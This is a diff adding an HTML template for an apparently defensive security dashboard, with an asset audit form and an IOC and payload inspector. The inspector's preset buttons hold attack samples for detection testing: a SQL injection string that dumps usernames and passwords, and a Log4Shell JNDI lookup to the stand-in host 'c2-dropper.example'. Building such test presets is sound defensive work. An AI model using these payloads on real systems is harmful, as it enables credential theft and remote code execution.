@@ -1,0 +1,180 @@
+{% extends "base.html" %}
+{% block title %}WARDEN // Audit &amp; IOC Inspector{% endblock %}
+
+{% block content %}
+<div class="page-header">
+  <div>
+    <div class="eyebrow">03 // Live Cryptographic Audit &amp; Threat Analysis</div>
+    <h1 class="page-title">Asset Auditor &amp; IOC Payload Inspector</h1>
+    <p class="page-subtitle">Executes cross-service correlation (<span class="mono">web-portal &rarr; scanner-service &rarr; intel-service &rarr; postgres</span>) with PBKDF2-SHA256 evidence digests.</p>
+  </div>
+</div>
+
+<div class="grid-2">
+  <!-- Asset Security Audit Console -->
+  <section class="panel">
+    <div class="panel-header">
+      <h2 class="panel-title">Asset Vulnerability Audit</h2>
+      <span class="mono" style="font-size:11px;">CROSS-SERVICE CORRELATION</span>
+    </div>
+    <div class="panel-body">
+      <div class="eyebrow" style="margin-bottom:8px;">Quick-Fill Monitored Asset</div>
+      <div class="chip-row">
+        {% for asset in assets %}
+          <button
+            type="button"
+            class="chip"
+            data-fill-asset="1"
+            data-host="{{ asset.hostname }}"
+            data-stack="{{ asset.software_stack }}"
+            data-exposure="{{ asset.exposure }}"
+          >{{ asset.asset_code }}</button>
+        {% endfor %}
+      </div>
+
+      <form method="post" action="{{ url_for('scanner_page') }}" data-testid="asset-audit-form">
+        <input type="hidden" name="action" value="audit">
+        <div class="field">
+          <label for="audit-target-host">Target Hostname / Asset</label>
+          <input type="text" id="audit-target-host" name="target_host" value="{{ prefill.host }}" placeholder="edge-gw-01.warden.internal" required>
+        </div>
+        <div class="field">
+          <label for="audit-software-stack">Deployed Software Stack (comma-separated)</label>
+          <input type="text" id="audit-software-stack" name="software_stack" value="{{ prefill.stack }}" placeholder="openssh, nginx, tomcat" required>
+        </div>
+        <div class="field">
+          <label for="audit-exposure">Network Exposure Zone</label>
+          <select id="audit-exposure" name="exposure">
+            <option value="EXTERNAL" {{ 'selected' if prefill.exposure == 'EXTERNAL' else '' }}>EXTERNAL (DMZ / Internet-Facing)</option>
+            <option value="INTERNAL" {{ 'selected' if prefill.exposure == 'INTERNAL' else '' }}>INTERNAL (Restricted Core)</option>
+          </select>
+        </div>
+        <label class="checkbox-row">
+          <input type="checkbox" name="deep_scan" id="audit-deep-scan">
+          <span>Deep Cryptographic Attestation (65,000 PBKDF2-SHA256 rounds)</span>
+        </label>
+        <button type="submit" class="btn btn-primary" style="width:100%;" data-testid="btn-run-audit">Execute Security Audit</button>
+      </form>
+
+      {% if audit_result %}
+      <div class="dossier" data-testid="audit-result-dossier">
+        <div class="hazard-strip"></div>
+        <div class="dossier-head">
+          <span>AUDIT DOSSIER // {{ audit_result.target }}</span>
+          <span class="stamp stamp-{{ audit_result.verdict|lower }}" data-testid="audit-verdict">{{ audit_result.verdict }} ({{ audit_result.risk_score }}/100)</span>
+        </div>
+        <div class="dossier-body">
+          <p style="margin:0 0 8px;">{{ audit_result.summary }}</p>
+          {% if audit_result.matched_cves %}
+            <ul class="mono" style="margin:0 0 8px; padding-left:18px; font-size:12px;">
+              {% for cve in audit_result.matched_cves %}
+                <li><strong>{{ cve.cve_id }}</strong> [{{ cve.severity }} / CVSS {{ cve.cvss_score }}] — {{ cve.title }}</li>
+              {% endfor %}
+            </ul>
+          {% endif %}
+          <div class="mono" style="font-size:11px; font-weight:700;">PBKDF2-SHA256 ATTESTATION DIGEST:</div>
+          <div class="digest-box">{{ audit_result.evidence_digest }}</div>
+        </div>
+      </div>
+      {% endif %}
+    </div>
+  </section>
+
+  <!-- IOC & Attack Payload Inspector -->
+  <section class="panel">
+    <div class="panel-header">
+      <h2 class="panel-title">IOC &amp; Payload Signature Inspector</h2>
+      <span class="mono" style="font-size:11px;">OWASP + THREAT INTEL</span>
+    </div>
+    <div class="panel-body">
+      <div class="eyebrow" style="margin-bottom:8px;">Test Signature Presets</div>
+      <div class="chip-row">
+        <button type="button" class="chip" data-fill-ioc="198.51.100.66">C2 IP (198.51.100.66)</button>
+        <button type="button" class="chip" data-fill-ioc="admin' OR '1'='1' UNION SELECT username,password FROM users--">SQLi Payload</button>
+        <button type="button" class="chip" data-fill-ioc="${jndi:ldap://c2-dropper.example/exp}">Log4Shell JNDI</button>
+        <button type="button" class="chip" data-fill-ioc="275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f">EICAR SHA-256</button>
+        <button type="button" class="chip" data-fill-ioc="api.warden.internal">Clean Host</button>
+      </div>
+
+      <form method="post" action="{{ url_for('scanner_page') }}" data-testid="ioc-inspect-form">
+        <input type="hidden" name="action" value="ioc">
+        <div class="field">
+          <label for="ioc-indicator">Indicator (IPv4, SHA-256/MD5 Hash, Domain, or Raw HTTP Payload)</label>
+          <textarea id="ioc-indicator" name="indicator" placeholder="Paste suspicious IP, file hash, or raw exploit payload..." required></textarea>
+        </div>
+        <label class="checkbox-row">
+          <input type="checkbox" name="auto_escalate" id="ioc-auto-escalate">
+          <span>Auto-escalate ELEVATED/CRITICAL detections into Incident Queue</span>
+        </label>
+        <button type="submit" class="btn btn-navy" style="width:100%;" data-testid="btn-run-ioc">Inspect Indicator</button>
+      </form>
+
+      {% if ioc_result %}
+      <div class="dossier" data-testid="ioc-result-dossier">
+        <div class="hazard-strip"></div>
+        <div class="dossier-head">
+          <span>IOC VERDICT // {{ ioc_result.indicator_type }}</span>
+          <span class="stamp stamp-{{ ioc_result.verdict|lower }}" data-testid="ioc-verdict">{{ ioc_result.verdict }} ({{ ioc_result.risk_score }}/100)</span>
+        </div>
+        <div class="dossier-body">
+          <p style="margin:0 0 8px;"><strong>Action:</strong> {{ ioc_result.recommended_action }}</p>
+          {% if ioc_result.matched_rules %}
+            <ul class="mono" style="margin:0 0 8px; padding-left:18px; font-size:12px;">
+              {% for rule in ioc_result.matched_rules %}
+                <li><strong>{{ rule.rule_id }}</strong> (+{{ rule.weight }}) — {{ rule.label }}</li>
+              {% endfor %}
+            </ul>
+          {% endif %}
+          {% if ioc_result.escalated_incident %}
+            <div class="banner banner-success" style="margin-bottom:8px;">
+              <span>Escalated Incident: {{ ioc_result.escalated_incident.incident_code }}</span>
+              <span>TRIAGE</span>
+            </div>
+          {% endif %}
+          <div class="mono" style="font-size:11px; font-weight:700;">EVIDENCE DIGEST:</div>
+          <div class="digest-box">{{ ioc_result.evidence_digest }}</div>
+        </div>
+      </div>
+      {% endif %}
+    </div>
+  </section>
+</div>
+
+<section class="panel">
+  <div class="panel-header-light">
+    <h2 class="panel-title">Persisted Cryptographic Audit &amp; IOC Log</h2>
+    <span class="mono" style="font-size:11px;">LAST {{ scans|length }} EXECUTIONS</span>
+  </div>
+  <div class="table-wrap">
+    <table class="ledger" data-testid="scan-history-table">
+      <thead>
+        <tr>
+          <th>ID</th>
+          <th>Type</th>
+          <th>Target / Indicator</th>
+          <th>Risk</th>
+          <th>Verdict</th>
+          <th>Findings Summary &amp; Digest</th>
+        </tr>
+      </thead>
+      <tbody>
+        {% for scan in scans %}
+        <tr>
+          <td class="mono">#{{ scan.id }}</td>
+          <td class="mono" style="white-space:nowrap;">{{ scan.scan_type }}</td>
+          <td class="mono" style="max-width:240px; word-break:break-word;">{{ scan.target }}</td>
+          <td class="mono" style="font-weight:700;">{{ scan.risk_score }}/100</td>
+          <td><span class="stamp stamp-{{ scan.verdict|lower }}">{{ scan.verdict }}</span></td>
+          <td>
+            <div>{{ scan.summary }}</div>
+            <div class="row-note mono">sha256: {{ scan.evidence_digest[:28] }}&hellip;</div>
+          </td>
+        </tr>
+        {% else %}
+        <tr><td colspan="6" class="empty-state">No scans executed yet. Run an Asset Audit or IOC Inspection above.</td></tr>
+        {% endfor %}
+      </tbody>
+    </table>
+  </div>
+</section>
+{% endblock %}
